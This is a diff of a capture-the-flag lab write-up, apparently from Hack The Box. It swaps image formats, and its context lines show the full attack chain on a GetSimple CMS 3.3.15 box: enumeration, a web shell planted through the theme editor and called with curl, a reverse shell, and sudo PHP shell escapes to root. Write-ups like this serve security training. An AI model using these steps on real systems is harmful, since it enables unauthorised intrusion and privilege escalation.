@@ -27,7 +27,7 @@ Privilege escalation was achieved through a misconfigured sudo permission on `/u
 4. **Post-Exploitation**: RCE granted a reverse shell as `www-data`, followed by LinEnum enumeration to identify local privilege escalation vectors.
 5. **Privilege Escalation**: A permissive sudo rule on `/usr/bin/php` enabled a shell escape to user `mrb3n`, and `root`.
 
-![[GettingStartedChain.png]]
+![[GettingStartedChain.webp]]
 
 # Walkthrough
 
@@ -37,7 +37,7 @@ Start off with `nmap` scan:
 ```shell
 sudo nmap -sV -sC --reason -oA standardscan $RHOST 
 ```
-![[Pasted image 20260628215443.png]]*Nmap scan revealing SSH on port 22 and HTTP on port 80 running Apache 2.4.41*
+![[Pasted image 20260628215443.webp]]*Nmap scan revealing SSH on port 22 and HTTP on port 80 running Apache 2.4.41*
 ## Web Enumeration
 
 Perform further enumeration into the discovered web server on port 80 - running `gobuster` to enumerate web directories:
@@ -45,7 +45,7 @@ Perform further enumeration into the discovered web server on port 80 - running 
 ```shell
 gobuster dir -u http://$RHOST/ -w /usr/share/seclists/Discovery/Web-Content/common.txt
 ```
-![[Pasted image 20260628220710.png]]
+![[Pasted image 20260628220710.webp]]
 *Output of web directory enumeration to reveal hidden paths*
 
 The `gobuster` scan revealed some interesting web directories that can be explored further:
@@ -57,20 +57,20 @@ The `gobuster` scan revealed some interesting web directories that can be explor
 - `/theme`
 
 Run `whatweb` to identify any interesting web applications in use:
-![[Pasted image 20260629081847.png]]
+![[Pasted image 20260629081847.webp]]
 *Output of whatweb verifying Apache 2.4.41*
 
 A lookup using `searchsploit` didn't find any specific vulnerability on `Apache 2.4.41`:
 ```shell
 searchsploit apache 2.4.41   
 ```
-![[Pasted image 20260629082551.png]]
+![[Pasted image 20260629082551.webp]]
 *Vulnerabilities found for Apache from searchsploit*
 
 ## Manual Web Enumeration
 
 Exploring the target web page at `http://gettingstarted.htb/`, revealing information that the web application is using `GetSimple CMS`.
-![[Pasted image 20260629111518.png]]
+![[Pasted image 20260629111518.webp]]
 *Target homepage showing GetSimple CMS*
 
 Navigating to the directories found from `gobuster` 
@@ -83,7 +83,7 @@ Disallow: /admin/
 ### /admin
 
 Navigating to `/admin` is greeted with a simple login page
-![[Pasted image 20260629112808.png]]
+![[Pasted image 20260629112808.webp]]
 *Login page found at /admin*
 ### /backups
 
@@ -95,27 +95,27 @@ Within the `/data` directory, two points of interest are identified:
 **`/data/cache`**
 
 A text file that reveals the current version of `3.3.15`, this value likely refers to the `GetSimple CMS` version.
-![[Pasted image 20260629120222.png]]
-![[Pasted image 20260629120059.png]]
+![[Pasted image 20260629120222.webp]]
+![[Pasted image 20260629120059.webp]]
 *Content of text file in /data/cache revealing outdated application version*
 **`/data/users`**
 
 This directory revealed an `admin.xml`. With content revealing a potential username `admin`:
-![[Pasted image 20260629131634.png]]
+![[Pasted image 20260629131634.webp]]
 *admin.xml found in /data/users*
-![[Pasted image 20260629131849.png]]
+![[Pasted image 20260629131849.webp]]
 *Content of admin.xml revealing username admin*
 
 ### /plugins
 
 This directory contained some `.php` plugins:
-![[Pasted image 20260629133424.png]]
+![[Pasted image 20260629133424.webp]]
 *Content of /plugins containing folders and .php files*
 ### /theme
 
 This directory had two folders that also had some `.php` files:
-![[Pasted image 20260629132329.png]]
-![[Pasted image 20260629132428.png]]
+![[Pasted image 20260629132329.webp]]
+![[Pasted image 20260629132428.webp]]
 *Contents of /theme containing .php files*
 ## Admin Page
 
@@ -124,7 +124,7 @@ Having identified a username of `admin` from `/data/users`.
 
 
 The admin page shows administrative functions available along with the disclosure of `GetSimple CMS v3.3.15`:
-![[Pasted image 20260629153610.png]]
+![[Pasted image 20260629153610.webp]]
 *Admin page showing administrative functions and version of GetSimple CMS*
 
 > [!danger] Research into `GetSimple CMS v3.3.15` revealed a Remote Code Execution (RCE) vulnerability. This vulnerability stems from insufficient input sanitation in the `theme-edit.php`, which allows arbitrary file upload via the theme editor.
@@ -133,7 +133,7 @@ The admin page shows administrative functions available along with the disclosur
 ### Update Theme template.php
 
 Within the admin panel under `Theme` you are able to `Edit Theme`, with this you have the ability to edit `/theme/Innovation/template.php`:
-![[Pasted image 20260629155000.png]]
+![[Pasted image 20260629155000.webp]]
 *Theme editor under the admin panel*
 ### Upload Web Shell
 
@@ -148,7 +148,7 @@ curl http://gettingstarted.htb/theme/Innovation/template.php?cmd=id
 ```
 Resulting in a successful command execution, confirming we have RCE:
 
-![[Pasted image 20260629155721.png]]
+![[Pasted image 20260629155721.webp]]
 *Output of curl confirming RCE with output from 'id'*
 
 Update the `template.php` with a reverse shell
@@ -165,7 +165,7 @@ Execute reverse shell by using `curl` to request the `template.php`, gaining she
 ```shell
 curl http://gettingstarted.htb/theme/Innovation/template.php
 ```
-![[Pasted image 20260630075356.png]]
+![[Pasted image 20260630075356.webp]]
 *Successful connection to shell, showcasing user www-data*
 ## Privilege Escalation 
 
@@ -195,13 +195,13 @@ Grep findings, signified by regex `"\[+\]"` and showing 3 lines below.
 grep -A 3 "\[+\]" linenum.txt         # All findings
 ```
 This identified a possible sudo pwnage at `/usr/bin/php`
-![[Pasted image 20260630081607.png]]
+![[Pasted image 20260630081607.webp]]
 *Grep output from linenum.txt on main findings, identifying a possible sudo pwnage through /usr/bin/php*
 
 Confirm sudo privilege with `sudo -l`
 
 
-![[Pasted image 20260630082001.png]]
+![[Pasted image 20260630082001.webp]]
 *Output revealing permissive sudo permissions for /usr/bin/php, allowing users to sudo as any other user with their privileges*
 
 Next is to find a list of users, this can be identified through `/etc/passwd` file:
@@ -209,21 +209,21 @@ Next is to find a list of users, this can be identified through `/etc/passwd` fi
 cat /etc/passwd | grep -v "nologin\|false"
 ```
 Users `root`, `sync`, and `mrb3n` are identified:
-![[Pasted image 20260630083319.png]]
+![[Pasted image 20260630083319.webp]]
 *Users identified from /etc/passwd*
 
 Using the permissive sudo privileges for `/usr/bin/php`, a PHP shell escape can be performed, resources for shell escape was gathered from [GTFObins](https://gtfobins.org/gtfobins/php/#shell). This allowed us to gain shell of user `mrb3n` and retrieve our `user.txt` flag.
 ```shell
 sudo -u mrb3n /usr/bin/php -r 'system("/bin/sh -i");'
 ```
-![[Pasted image 20260630084535.png]]
+![[Pasted image 20260630084535.webp]]
 *PHP escape running sudo as mrb3n granted shell into user account*
 
 Since sudo permissions are permitted `(ALL : ALL)`, we can run the same command as `root` to gain their shell and find the `root.txt` flag
 ```shell
 sudo -u root /usr/bin/php -r 'system("/bin/sh -i");'
 ```
-![[Pasted image 20260630084749.png]]
+![[Pasted image 20260630084749.webp]]
 *PHP escape running sudo as root granted shell into root account*
 
 
